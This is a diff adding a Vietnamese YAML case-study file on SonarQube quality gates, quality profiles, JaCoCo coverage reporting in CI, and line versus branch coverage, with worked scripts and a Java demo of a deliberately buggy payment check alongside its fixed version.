@@ -1,0 +1,2849 @@
+caseStudy:
+  - groupID: 1
+    groupName: "Khởi tạo đánh giá liên tục, phạm vi mã mới và quality profile"
+    cases:
+      - index: 0
+        situation: "Một nhóm vừa bật công cụ đánh giá chất lượng liên tục cho kho mã Java mười năm tuổi và nhận hàng nghìn cảnh báo trong lần quét đầu; trưởng nhóm cần xác định cách đo hiện trạng, ưu tiên cải thiện và tránh làm tắc luồng phát hành."
+        resolve: "Áp dụng chiến lược 'Clean as You Code': giữ nguyên dữ liệu quét ban đầu làm đường chuẩn (baseline), chỉ đặt Quality Gate chặn trên New Code (mã mới hoặc mã vừa chỉnh sửa) để không làm tắc luồng phát hành hiện tại, đồng thời phân loại nhóm nợ cũ (ưu tiên xử lý ngay các lỗi bảo mật nghiêm trọng và lỗi logic ở các module hay thay đổi nhất theo từng sprint)."
+        knowledge: "Kho mã kế thừa (legacy codebase) luôn tích lũy nợ kỹ thuật qua nhiều năm; cố gắng sửa toàn bộ cảnh báo cũ cùng lúc gây rủi ro hồi quy và tê liệt phát hành, trong khi khóa chặt chất lượng trên New Code giúp ngăn nợ mới phát sinh và cải thiện dần phần mã đang chạm tới."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Khi mới bật Continuous Inspection cho kho mã 10 năm tuổi (ví dụ 150.000 dòng mã với 4.800 Code Smells, 120 Bugs, 18 Vulnerabilities tích lũy), nhóm cấu hình Quality Gate kiểm tra trên **Overall Code** (`Total Bugs == 0`, `Overall Coverage >= 80%`) ngay từ ngày đầu.
+          - **Phản ví dụ lỗi:** Một lập trình viên mở PR chỉ sửa 4 dòng tính thuế ở `InvoiceService.java` (đã viết unit test phủ 100% cho 4 dòng đó), nhưng Quality Gate báo `FAILED` vì toàn dự án còn 4.800 issues cũ và coverage tổng thể chỉ đạt 24%. Hệ quả là mọi PR bị đóng băng hoặc nhóm buộc phải tắt luôn Quality Gate.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Clean as You Code Baseline + Gate)
+
+          Bộ cấu hình hoàn chỉnh dưới đây thiết lập baseline ban đầu bằng `sonar-project.properties` và kịch bản khởi tạo **Clean as You Code** qua SonarQube API (khóa chặt `New Code`, không chặn phát hành vì nợ cũ):
+
+          ```properties
+          # sonar-project.properties - Khoi tao baseline cho du an legacy Java
+          sonar.projectKey=legacy-erp-core
+          sonar.projectName=Legacy ERP Core
+          sonar.sources=src/main/java
+          sonar.tests=src/test/java
+          sonar.java.binaries=target/classes
+          sonar.coverage.jacoco.xmlReportPaths=target/site/jacoco/jacoco.xml
+
+          # Xac dinh New Code dua tren nhanh chinh hoac moc phien ban phat hanh
+          sonar.newCode.referenceBranch=main
+          sonar.scm.provider=git
+          ```
+
+          ```bash
+          #!/usr/bin/env bash
+          set -euo pipefail
+
+          SONAR_HOST="https://sonarqube.internal"
+          PROJECT_KEY="legacy-erp-core"
+          GATE_NAME="Clean-As-You-Code-Legacy"
+
+          # 1. Tao Quality Gate chi chan tren New Code (khong chan tren Overall Code)
+          GATE_JSON=$(curl -sS -u "${SONAR_TOKEN}:" -X POST "${SONAR_HOST}/api/qualitygates/create?name=${GATE_NAME}")
+          GATE_ID=$(echo "${GATE_JSON}" | python3 -c "import sys,json; print(json.load(sys.stdin)['id'])")
+
+          # Dieu kien 1: 0 loi moi (Reliability/Security/Maintainability) tren New Code
+          curl -sS -u "${SONAR_TOKEN}:" -X POST "${SONAR_HOST}/api/qualitygates/create_condition" \
+            -d "gateName=${GATE_NAME}" -d "metric=new_violations" -d "op=GT" -d "error=0"
+
+          # Dieu kien 2: Coverage tren New Code >= 80%
+          curl -sS -u "${SONAR_TOKEN}:" -X POST "${SONAR_HOST}/api/qualitygates/create_condition" \
+            -d "gateName=${GATE_NAME}" -d "metric=new_coverage" -d "op=LT" -d "error=80"
+
+          # Dieu kien 3: Ty le trung lap tren New Code <= 3%
+          curl -sS -u "${SONAR_TOKEN}:" -X POST "${SONAR_HOST}/api/qualitygates/create_condition" \
+            -d "gateName=${GATE_NAME}" -d "metric=new_duplicated_lines_density" -d "op=GT" -d "error=3"
+
+          # Dieu kien 4: Security Hotspots tren New Code phai duoc review 100%
+          curl -sS -u "${SONAR_TOKEN}:" -X POST "${SONAR_HOST}/api/qualitygates/create_condition" \
+            -d "gateName=${GATE_NAME}" -d "metric=new_security_hotspots_reviewed" -d "op=LT" -d "error=100"
+
+          # 2. Gan Quality Gate cho du an va dat moc baseline
+          curl -sS -u "${SONAR_TOKEN}:" -X POST "${SONAR_HOST}/api/qualitygates/select" \
+            -d "projectKey=${PROJECT_KEY}" -d "gateName=${GATE_NAME}"
+
+          # 3. Trich xuat danh sach no cu uu tien cao (Vulnerability/Bug CRITICAL+BLOCKER) de dua vao backlog sprint
+          curl -sS -u "${SONAR_TOKEN}:" \
+            "${SONAR_HOST}/api/issues/search?componentKeys=${PROJECT_KEY}&inNewCodePeriod=false&severities=BLOCKER,CRITICAL&types=VULNERABILITY,BUG&ps=50" \
+            > legacy-priority-backlog.json
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy quét baseline và kiểm chứng cổng chất lượng:**
+            ```bash
+            mvn clean test jacoco:report sonar:sonar \
+              -Dsonar.host.url=https://sonarqube.internal \
+              -Dsonar.token="${SONAR_TOKEN}"
+            curl -sS -u "${SONAR_TOKEN}:" \
+              "https://sonarqube.internal/api/qualitygates/project_status?projectKey=legacy-erp-core"
+            ```
+          - **Case biên thực hành:**
+            1. Tạo nhánh tính năng sửa 10 dòng trong một lớp legacy 10 năm tuổi nhưng không viết test cho 10 dòng vừa sửa: xác minh Quality Gate chỉ tính `new_coverage` trên 10 dòng mới sửa đó và chặn PR đúng mục tiêu mà không đụng tới 4.800 issues cũ.
+            2. Kết hợp `legacy-priority-backlog.json` với danh sách top 10 tệp thay đổi nhiều nhất trong 90 ngày (`git log --since="90 days ago" --name-only --pretty=format: | sort | uniq -c | sort -rn | head -n 10`) để xử lý dần nợ kỹ thuật có rủi ro cao nhất.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        situation: "Một pull request chỉ thay đổi ba phương thức nhưng quality gate thất bại vì độ bao phủ kiểm thử của toàn dự án thấp từ nhiều năm trước; nhóm cần làm rõ phạm vi đánh giá mã mới trong quy trình review."
+        resolve: "Cấu hình lại điều kiện Quality Gate trên pull request và nhánh chính chỉ kiểm tra ngưỡng coverage và issues trên New Code (ví dụ `Coverage on New Code >= 80%`, `New Issues = 0`), tách biệt với ngưỡng Overall Code chỉ dùng để theo dõi xu hướng dài hạn hoặc hạ dần theo lộ trình nâng cấp của từng sprint."
+        knowledge: "Đánh giá liên tục phân biệt rõ chỉ số trên mã mới (New Code) và mã tổng thể (Overall Code); áp đặt ngưỡng Overall Code cao lên PR nhỏ sẽ chặn các thay đổi hợp lệ không liên quan tới phần mã cũ."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Quality Gate đang chứa điều kiện `coverage < 80` (Overall Code) thay vì `new_coverage < 80` (New Code). Vì đánh giá Pull Request cần phản hồi phạm vi thay đổi của chính PR đó, điều kiện Overall Code kéo toàn bộ lịch sử thiếu test của kho mã vào quyết định merge.
+          - **Phản ví dụ lỗi:** Dự án có 50.000 dòng mã cũ với coverage 32%. PR #412 sửa 3 phương thức (tổng 45 dòng thực thi) và viết test phủ 42/45 dòng (`93.3%` trên New Code). Sau khi hợp nhất số liệu, `Overall Coverage` chỉ tăng từ `32.00%` lên `32.05%` (< `80%`), khiến PR bị đánh dấu `Quality Gate Failed` dù đạt chuẩn hoàn toàn trên phần mã vừa viết.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Before -> After CI + Quality Gate)
+
+          Workflow GitHub Actions và script đồng bộ Quality Gate dưới đây tách biệt rõ phạm vi **New Code** cho PR Gate với **Overall Code** cho báo cáo xu hướng:
+
+          ```yaml
+          # .github/workflows/pr-quality-gate.yml
+          name: Pull Request Continuous Inspection
+          on:
+            pull_request:
+              branches: [ main ]
+
+          jobs:
+            inspect-pr:
+              runs-on: ubuntu-latest
+              steps:
+                - uses: actions/checkout@v4
+                  with:
+                    # Bat buoc fetch day du lich su de tinh chinh xac diff New Code giua PR va main
+                    fetch-depth: 0
+
+                - uses: actions/setup-java@v4
+                  with:
+                    distribution: temurin
+                    java-version: '21'
+                    cache: maven
+
+                - name: Build, Test and Generate JaCoCo Report
+                  run: mvn clean verify
+
+                - name: Verify Coverage Report Exists
+                  run: test -s target/site/jacoco/jacoco.xml
+
+                - name: SonarQube PR Analysis (New Code Scope)
+                  env:
+                    SONAR_TOKEN: ${{ secrets.SONAR_TOKEN }}
+                    SONAR_HOST_URL: ${{ vars.SONAR_HOST_URL }}
+                  run: |
+                    mvn sonar:sonar \
+                      -Dsonar.host.url="${SONAR_HOST_URL}" \
+                      -Dsonar.pullrequest.key="${{ github.event.pull_request.number }}" \
+                      -Dsonar.pullrequest.branch="${{ github.head_ref }}" \
+                      -Dsonar.pullrequest.base="${{ github.base_ref }}" \
+                      -Dsonar.qualitygate.wait=true
+          ```
+
+          ```bash
+          # Script kiem tra & thay the dieu kien Overall Coverage (gay chan PR nho) bang New Coverage
+          # BEFORE (sai pham vi): metric=coverage, op=LT, error=80
+          # AFTER  (dung pham vi): metric=new_coverage, op=LT, error=80
+          curl -sS -u "${SONAR_TOKEN}:" \
+            "https://sonarqube.internal/api/qualitygates/show?name=Team-Default-Gate" | jq '.conditions'
+
+          # Xoa dieu kien Overall coverage (gia su condition id=102) va them dieu kien new_coverage
+          curl -sS -u "${SONAR_TOKEN}:" -X POST \
+            "https://sonarqube.internal/api/qualitygates/delete_condition?id=102"
+
+          curl -sS -u "${SONAR_TOKEN}:" -X POST \
+            "https://sonarqube.internal/api/qualitygates/create_condition" \
+            -d "gateName=Team-Default-Gate" -d "metric=new_coverage" -d "op=LT" -d "error=80"
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm chứng trên Pull Request:**
+            ```bash
+            curl -sS -u "${SONAR_TOKEN}:" \
+              "https://sonarqube.internal/api/measures/component?component=my-service&pullRequest=412&metricKeys=new_coverage,coverage,new_lines_to_cover"
+            ```
+            Xác nhận trường `conditions` của PR chỉ đánh giá `new_coverage`, `new_violations`, `new_duplicated_lines_density`, còn `coverage` tổng thể chỉ hiển thị thông tin tham khảo.
+          - **Case biên thực hành:**
+            1. Kiểm tra trường hợp PR chỉ sửa 10 dòng (< 20 dòng ngưỡng bỏ qua coverage mặc định của một số công cụ): xác minh chính sách nhóm xem có cần đặt `sonar.coverage.newCodeMinimumLines` hay kiểm tra thủ công khi sửa logic nhạy cảm.
+            2. Thử mở PR sửa 1 dòng trong hàm cũ 50 dòng chưa có test: chỉ dòng mới sửa (hoặc khối lệnh thay đổi) bị tính vào `new_lines_to_cover`, giúp lập trình viên bổ sung test đúng vùng vừa chạm tới.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        situation: "Hai dự án dùng chung bộ rule mặc định dù một dự án là thư viện Java và dự án kia có cả frontend; cảnh báo không phù hợp xuất hiện dày đặc khiến lập trình viên dần bỏ qua kết quả phân tích."
+        resolve: "Tách và tùy biến Quality Profile theo từng ngôn ngữ và đặc thù kiến trúc dự án (kế thừa từ profile chuẩn như Sonar way nhưng tắt hoặc hạ mức các rule không phù hợp với thư viện backend hay mã frontend, bổ sung rule thực sự cần cho từng ngữ cảnh), kèm quy trình rà soát định kỳ loại bỏ các rule tạo nhiễu cao (alert fatigue)."
+        knowledge: "Quality Profile quyết định tập hợp rule áp dụng cho từng ngôn ngữ/loại dự án; một bộ quy tắc rập khuôn không phân biệt ngữ cảnh sinh ra cảnh báo nhiễu (noise), làm giảm niềm tin và khiến lập trình viên phớt lờ cả cảnh báo quan trọng."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Cả hai dự án cùng gắn vào một Quality Profile mặc định (`Sonar way` chung hoặc profile tự tạo không phân nhánh). Thư viện Java thuần nhận hàng loạt cảnh báo liên quan quy ước ứng dụng web/serialization không áp dụng, trong khi dự án có frontend bị áp rule khắt khe về complexity/comment của code sinh mẫu hoặc cấu trúc UI.
+          - **Phản ví dụ lỗi:** Trong một sprint, bộ phận phân tích sinh 340 cảnh báo `MINOR/INFO` dạng stylistic/false-noise (ví dụ cảnh báo đặt tên hằng số DSL hoặc quy tắc `TODO` nội bộ). Tỷ lệ cảnh báo bị đánh dấu `Won't Fix` vượt 65%, dẫn đến hiện tượng **alert fatigue**: khi một cảnh báo `CRITICAL` thật về NPE/resource leak xuất hiện ở dòng 180, lập trình viên lướt qua không đọc.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Tách Quality Profile theo ngữ cảnh dự án)
+
+          Script API dưới đây minh họa cách kế thừa từ `Sonar way` để tạo 2 Quality Profile tách biệt (`java-core-library` cho thư viện Java và `fullstack-portal-java` / `fullstack-portal-ts` cho ứng dụng web), cấu hình riêng rule và gán đúng dự án:
+
+          ```bash
+          #!/usr/bin/env bash
+          set -euo pipefail
+
+          SONAR_HOST="https://sonarqube.internal"
+
+          # 1. Tao Quality Profile cho Java Core Library (ke thua tu 'Sonar way')
+          curl -sS -u "${SONAR_TOKEN}:" -X POST "${SONAR_HOST}/api/qualityprofiles/create" \
+            -d "language=java" -d "name=Java-Core-Library"
+          curl -sS -u "${SONAR_TOKEN}:" -X POST "${SONAR_HOST}/api/qualityprofiles/change_parent" \
+            -d "language=java" -d "qualityProfile=Java-Core-Library" -d "parentQualityProfile=Sonar way"
+
+          # Lay key cua profile moi
+          LIB_KEY=$(curl -sS -u "${SONAR_TOKEN}:" \
+            "${SONAR_HOST}/api/qualityprofiles/search?language=java&qualityProfile=Java-Core-Library" \
+            | python3 -c "import sys,json; print(json.load(sys.stdin)['profiles'][0]['key'])")
+
+          # Bat rule quan trong cho thu vien (vd: public API nullability / equals-hashCode contract)
+          curl -sS -u "${SONAR_TOKEN}:" -X POST "${SONAR_HOST}/api/qualityprofiles/activate_rule" \
+            -d "key=${LIB_KEY}" -d "rule=java:S1206" -d "severity=MAJOR"
+          # Tat rule khong phu hop ngu canh thu vien/framework (vd: rule chi danh cho Spring Controller)
+          curl -sS -u "${SONAR_TOKEN}:" -X POST "${SONAR_HOST}/api/qualityprofiles/deactivate_rule" \
+            -d "key=${LIB_KEY}" -d "rule=java:S1135"
+
+          # 2. Tao Quality Profile rieng cho du an Fullstack (Java + TypeScript)
+          curl -sS -u "${SONAR_TOKEN}:" -X POST "${SONAR_HOST}/api/qualityprofiles/create" \
+            -d "language=ts" -d "name=Frontend-Web-Portal"
+          curl -sS -u "${SONAR_TOKEN}:" -X POST "${SONAR_HOST}/api/qualityprofiles/change_parent" \
+            -d "language=ts" -d "qualityProfile=Frontend-Web-Portal" -d "parentQualityProfile=Sonar way"
+
+          # 3. Gan dung profile cho tung du an
+          curl -sS -u "${SONAR_TOKEN}:" -X POST "${SONAR_HOST}/api/qualityprofiles/add_project" \
+            -d "language=java" -d "qualityProfile=Java-Core-Library" -d "project=core-sdk-java"
+          curl -sS -u "${SONAR_TOKEN}:" -X POST "${SONAR_HOST}/api/qualityprofiles/add_project" \
+            -d "language=ts" -d "qualityProfile=Frontend-Web-Portal" -d "project=customer-portal-web"
+          ```
+
+          ```yaml
+          # Quy trinh review Quality Profile dinh ky (profile-governance.yml - luu trong Git)
+          quality_profile_policy:
+            review_cadence: monthly
+            noise_threshold:
+              # Rule nao co > 40% false_positive / wontfix trong 30 ngay se duoc dua ra hop triage
+              max_dismissal_ratio: 0.40
+            graduation_rule:
+              # Rule moi bat trong 2 tuan dau o muc INFO de do nhieu truoc khi nang len MAJOR
+              pilot_severity: INFO
+              pilot_duration_days: 14
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm chứng tỷ lệ nhiễu (dismissal ratio) của từng rule và đối chiếu diff profile:**
+            ```bash
+            # Xem lich su thay doi va so sanh rule giua Sonar way voi Java-Core-Library
+            curl -sS -u "${SONAR_TOKEN}:" \
+              "https://sonarqube.internal/api/qualityprofiles/changelog?language=java&qualityProfile=Java-Core-Library"
+            curl -sS -u "${SONAR_TOKEN}:" \
+              "https://sonarqube.internal/api/issues/search?componentKeys=core-sdk-java&statuses=FALSE-POSITIVE,WONTFIX&facets=rules"
+            ```
+          - **Case biên thực hành:**
+            1. Thử bật một rule mới ở mức `INFO` trong 14 ngày trên `Java-Core-Library`: đo số issue phát sinh trước khi nâng lên ngưỡng chặn Quality Gate.
+            2. Đảm bảo không bao giờ sửa trực tiếp profile built-in `Sonar way`, luôn kế thừa (child profile) để dễ nâng cấp khi analyzer cập nhật rule mặc định mới.
+        readmeRelated:
+          anchorList: []
+  - groupID: 2
+    groupName: "Đo lường và diễn giải chỉ số coverage, duplication, complexity"
+    cases:
+      - index: 0
+        situation: "Sau một tháng, nhóm tăng ngưỡng coverage trên quality gate nhưng nhiều PR bị chặn vì thiếu báo cáo kiểm thử dù bài test chạy thành công; người phụ trách CI cần xác minh luồng sinh và chuyển dữ liệu đo lường."
+        resolve: "Kiểm tra thứ tự bước trong CI pipeline bảo đảm tác vụ chạy test kèm plugin sinh báo cáo coverage (như `jacoco:report` tạo tệp `jacoco.xml`) chạy xong trước bước chạy scanner, xác nhận thuộc tính đường dẫn báo cáo (`sonar.coverage.jacoco.xmlReportPaths`) trỏ đúng vị trí tệp XML thực tế được sinh và không bị bỏ qua khi chỉ có thay đổi một số module."
+        knowledge: "Công cụ phân tích chất lượng tĩnh (scanner) thường không tự thực thi test mà chỉ đọc lại tệp báo cáo coverage do build tool/test runner xuất ra; sai thứ tự step hoặc sai đường dẫn tệp báo cáo sẽ làm coverage ghi nhận bằng 0% hoặc thiếu dữ liệu."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Máy quét (SonarScanner / Maven Sonar plugin) chỉ đọc tệp XML đầu ra từ JaCoCo chứ không tự chạy unit test hay đọc trực tiếp tệp nhị phân `jacoco.exec`. Nhóm vừa nâng `new_coverage >= 80%`, nhưng pipeline chỉ chạy `mvn test` (tạo `jacoco.exec` mà không gọi goal `jacoco:report` tạo `jacoco.xml`), hoặc cấu hình `sonar.coverage.jacoco.xmlReportPaths` trỏ nhầm đường dẫn (`target/jacoco.xml` thay vì `target/site/jacoco/jacoco.xml`).
+          - **Phản ví dụ lỗi:** Log CI ghi `Tests run: 142, Failures: 0`, nhưng scanner in cảnh báo `INFO: No coverage report can be found with sonar.coverage.jacoco.xmlReportPaths='target/jacoco.xml'`. Dashboard ghi nhận `New Coverage = 0.0%` và chặn toàn bộ PR dù test vừa chạy xanh 100%.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Before -> After Maven + CI Pipeline)
+
+          ```xml
+          <!-- pom.xml: Cau hinh JaCoCo chuan bao dam sinh jacoco.xml trong pha verify -->
+          <project xmlns="http://maven.apache.org/POM/4.0.0"
+                   xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance"
+                   xsi:schemaLocation="http://maven.apache.org/POM/4.0.0 https://maven.apache.org/xsd/maven-4.0.0.xsd">
+            <modelVersion>4.0.0</modelVersion>
+            <groupId>com.example</groupId>
+            <artifactId>billing-service</artifactId>
+            <version>1.0.0</version>
+
+            <properties>
+              <jacoco.version>0.8.12</jacoco.version>
+              <sonar.coverage.jacoco.xmlReportPaths>${project.build.directory}/site/jacoco/jacoco.xml</sonar.coverage.jacoco.xmlReportPaths>
+            </properties>
+
+            <build>
+              <plugins>
+                <plugin>
+                  <groupId>org.jacoco</groupId>
+                  <artifactId>jacoco-maven-plugin</artifactId>
+                  <version>${jacoco.version}</version>
+                  <executions>
+                    <!-- 1. Gan agent do khi chay test -->
+                    <execution>
+                      <id>prepare-agent</id>
+                      <goals>
+                        <goal>prepare-agent</goal>
+                      </goals>
+                    </execution>
+                    <!-- 2. Sinh tep XML tu jacoco.exec sau khi test hoan tat -->
+                    <execution>
+                      <id>report</id>
+                      <phase>test</phase>
+                      <goals>
+                        <goal>report</goal>
+                      </goals>
+                    </execution>
+                  </executions>
+                </plugin>
+              </plugins>
+            </build>
+          </project>
+          ```
+
+          ```yaml
+          # .github/workflows/ci-coverage-check.yml
+          # BEFORE (Loi): Chay sonar:sonar truoc jacoco:report hoac dung 'mvn test' khi report gan o phase 'verify'
+          # AFTER  (Chuan): Chay test + report -> fail-fast neu thieu XML -> moi chay scanner
+          jobs:
+            build-and-inspect:
+              runs-on: ubuntu-latest
+              steps:
+                - uses: actions/checkout@v4
+                  with:
+                    fetch-depth: 0
+                - uses: actions/setup-java@v4
+                  with:
+                    distribution: temurin
+                    java-version: '21'
+                - name: Run tests and emit JaCoCo XML
+                  run: mvn clean test jacoco:report
+                - name: Fail fast if JaCoCo XML report is missing or empty
+                  run: |
+                    REPORT="target/site/jacoco/jacoco.xml"
+                    if [ ! -s "${REPORT}" ]; then
+                      echo "ERROR: Missing coverage report at ${REPORT}" >&2
+                      exit 1
+                    fi
+                - name: Run SonarScanner
+                  env:
+                    SONAR_TOKEN: ${{ secrets.SONAR_TOKEN }}
+                  run: |
+                    mvn sonar:sonar \
+                      -Dsonar.host.url=https://sonarqube.internal \
+                      -Dsonar.coverage.jacoco.xmlReportPaths=target/site/jacoco/jacoco.xml \
+                      -Dsonar.qualitygate.wait=true
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm chứng luồng sinh báo cáo tại local trước khi đẩy lên CI:**
+            ```bash
+            mvn clean test jacoco:report
+            ls -lh target/jacoco.exec target/site/jacoco/jacoco.xml
+            mvn sonar:sonar -Dsonar.host.url=https://sonarqube.internal -X | grep -i "jacoco"
+            ```
+            Kiểm tra dòng log `Sensor JaCoCo XML Report Importer` không báo `not found` mà báo `Importing 1 report(s)`.
+          - **Case biên thực hành:**
+            1. Thử dùng `-Dmaven.test.skip=true` vs `-DskipTests`: quan sát cách Surefire bỏ qua test khiến `jacoco.exec` không sinh ra và bước fail-fast chặn kịp thời trước khi gửi số `0%` lên server.
+            2. Với dự án Gradle, đối chiếu cấu hình bắt buộc `jacocoTestReport { reports { xml.required = true } }` và `tasks.sonar { dependsOn tasks.jacocoTestReport }`.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        situation: "Một dịch vụ đạt độ bao phủ dòng cao nhưng lỗi ở nhánh xử lý giao dịch thất bại vẫn lọt sang production; quản lý muốn hiểu hạn chế của chỉ số line coverage khi đánh giá chất lượng kiểm thử."
+        resolve: "Bổ sung theo dõi chỉ số Branch/Condition Coverage (bao phủ mọi nhánh `if/else`, `try/catch`, điều kiện biên) thay vì chỉ nhìn Line Coverage, rà soát lại các assertion trong test để bảo đảm bài test thực sự kiểm chứng kết quả đầu ra và trạng thái lỗi chứ không chỉ chạy lướt qua dòng lệnh, và cân nhắc áp dụng Mutation Testing (như PITest) cho các luồng giao dịch trọng yếu."
+        knowledge: "Line Coverage chỉ đo xem dòng mã có được thực thi ít nhất một lần khi chạy test hay không chứ không kiểm tra tính đúng đắn của assertion hay tất cả tổ hợp rẽ nhánh logic; đạt line coverage cao vẫn có thể bỏ sót nhánh lỗi hoặc thiếu kiểm chứng hành vi."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Đội chỉ nhìn **Line Coverage** (`>= 85%`) mà bỏ qua **Branch Coverage** và chất lượng **Assertions**. Khi một dòng `if (gatewayOk && balance >= amount)` hoặc `return failed ? fallback() : proceed()` nằm gọn trên 1 dòng hoặc nhánh `catch`/nhánh thất bại chỉ chiếm vài dòng, test chạy nhánh thành công đã phủ hầu hết dòng lệnh nhưng hoàn toàn bỏ qua nhánh giao dịch lỗi (hoặc gọi hàm trong test nhưng không assert trạng thái sau khi lỗi).
+          - **Phản ví dụ lỗi:** Trong `TransactionService`, hàm `charge()` đạt **87.5% Line Coverage** (7/8 dòng được chạy) dù test chỉ thử trường hợp giao dịch thành công và không assert mã lỗi khi cổng thanh toán từ chối (`declined == true`). Lỗi `charge()` vẫn trả `APPROVED` khi cổng thanh toán trả `false` lọt thẳng lên production.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Before -> After Java Demo)
+
+          Chương trình Java độc lập dưới đây minh họa cùng một lớp `TransactionService` có lỗi ở nhánh thất bại: bộ test **Before** đạt line coverage cao nhưng không phát hiện lỗi, còn bộ test **After** kiểm tra đầy đủ nhánh điều kiện và assertion hành vi giúp bắt lỗi ngay:
+
+          ```java
+          import java.util.concurrent.atomic.AtomicInteger;
+
+          public class LineVsBranchCoverageDemo {
+
+              record TxResult(String status, long debitedAmount) {}
+
+              interface PaymentGateway {
+                  boolean authorize(String orderId, long amount);
+              }
+
+              // Lop co loi tiem an o nhanh xu ly that bai / dieu kien bien
+              static final class BuggyTransactionService {
+                  private final PaymentGateway gateway;
+                  private long balance;
+
+                  BuggyTransactionService(PaymentGateway gateway, long initialBalance) {
+                      this.gateway = gateway;
+                      this.balance = initialBalance;
+                  }
+
+                  public TxResult charge(String orderId, long amount) {
+                      if (amount <= 0) {
+                          throw new IllegalArgumentException("Amount must be positive");
+                      }
+                      boolean authorized = gateway.authorize(orderId, amount);
+                      // LOI: Dung '||' thay vi '&&' hoac quen return FAILED khi !authorized!
+                      if (authorized || balance >= amount) {
+                          balance -= amount;
+                          return new TxResult("APPROVED", amount);
+                      }
+                      return new TxResult("DECLINED", 0);
+                  }
+
+                  public long balance() {
+                      return balance;
+                  }
+              }
+
+              // Phien ban da sua dung logic nhanh that bai
+              static final class FixedTransactionService {
+                  private final PaymentGateway gateway;
+                  private long balance;
+
+                  FixedTransactionService(PaymentGateway gateway, long initialBalance) {
+                      this.gateway = gateway;
+                      this.balance = initialBalance;
+                  }
+
+                  public TxResult charge(String orderId, long amount) {
+                      if (amount <= 0) {
+                          throw new IllegalArgumentException("Amount must be positive");
+                      }
+                      boolean authorized = gateway.authorize(orderId, amount);
+                      if (!authorized || balance < amount) {
+                          return new TxResult("DECLINED", 0);
+                      }
+                      balance -= amount;
+                      return new TxResult("APPROVED", amount);
+                  }
+
+                  public long balance() {
+                      return balance;
+                  }
+              }
+
+              // ================= BEFORE: Test dat line coverage cao nhung bo sot nhanh + thieu assertion =================
+              static void legacyHighLineCoverageTestSuite() {
+                  BuggyTransactionService svc = new BuggyTransactionService((id, amt) -> true, 1000);
+                  // Chi chay 1 happy-path -> da phu gan het cac dong lenh trong charge()
+                  TxResult r = svc.charge("ORD-1", 200);
+                  if (!"APPROVED".equals(r.status())) {
+                      throw new AssertionError("Happy path failed");
+                  }
+                  // Quen test nhanh: (authorized == false && balance >= amount) -> loi lot qua!
+              }
+
+              // ================= AFTER: Bao phu Branch/Condition Coverage + Assert trang thai that bai =================
+              static void verifyBranchAndBehavior(FixedTransactionServiceFactory factory) {
+                  // Nhanh 1: Happy path -> APPROVED & tru so du
+                  var svcOk = factory.create((id, amt) -> true, 1000);
+                  TxResult ok = svcOk.charge("ORD-1", 200);
+                  check("APPROVED".equals(ok.status()) && ok.debitedAmount() == 200, "Happy path status/amount sai");
+
+                  // Nhanh 2: Gateway tu choi du so du du -> BAT BUOC DECLINED & KHONG tru tien!
+                  AtomicInteger gatewayCalls = new AtomicInteger();
+                  var svcDeclined = factory.create((id, amt) -> {
+                      gatewayCalls.incrementAndGet();
+                      return false;
+                  }, 1000);
+                  TxResult declined = svcDeclined.charge("ORD-2", 200);
+                  check(gatewayCalls.get() == 1, "Phai goi gateway");
+                  check("DECLINED".equals(declined.status()) && declined.debitedAmount() == 0,
+                          "Loi nghiem trong: Gateway tu choi nhung van APPROVED -> " + declined);
+
+                  // Nhanh 3: Gateway duyet nhung so du khong du -> DECLINED
+                  var svcLowBal = factory.create((id, amt) -> true, 100);
+                  TxResult low = svcLowBal.charge("ORD-3", 200);
+                  check("DECLINED".equals(low.status()) && low.debitedAmount() == 0, "Thieu so du phai DECLINED");
+
+                  // Nhanh 4: So tien bien <= 0 -> nem ngoai le
+                  boolean threw = false;
+                  try {
+                      svcLowBal.charge("ORD-4", 0);
+                  } catch (IllegalArgumentException expected) {
+                      threw = true;
+                  }
+                  check(threw, "So tien <= 0 phai bi tu choi");
+              }
+
+              @FunctionalInterface
+              interface ServiceInvoker {
+                  TxResult charge(String orderId, long amount);
+              }
+
+              @FunctionalInterface
+              interface FixedTransactionServiceFactory {
+                  ServiceInvoker create(PaymentGateway gw, long balance);
+              }
+
+              private static void check(boolean cond, String msg) {
+                  if (!cond) throw new AssertionError(msg);
+              }
+
+              public static void main(String[] args) {
+                  // Phan vi du Before: chay XANH tren BuggyTransactionService du co loi nghiem trong!
+                  legacyHighLineCoverageTestSuite();
+
+                  // Chung minh bo test Branch Coverage bat duoc loi ngay tren BuggyTransactionService
+                  boolean caughtBug = false;
+                  try {
+                      verifyBranchAndBehavior((gw, bal) -> new BuggyTransactionService(gw, bal)::charge);
+                  } catch (AssertionError expected) {
+                      caughtBug = true;
+                  }
+                  check(caughtBug, "Bo test branch coverage phai phat hien duoc loi trong BuggyTransactionService");
+
+                  // After: FixedTransactionService vuot qua toan bo cac nhanh & assertion
+                  verifyBranchAndBehavior((gw, bal) -> new FixedTransactionService(gw, bal)::charge);
+                  System.out.println("LineVsBranchCoverageDemo PASSED: Branch + Assertion tests caught the bug!");
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Biên dịch và chạy kiểm chứng:**
+            ```bash
+            javac LineVsBranchCoverageDemo.java && java LineVsBranchCoverageDemo
+            ```
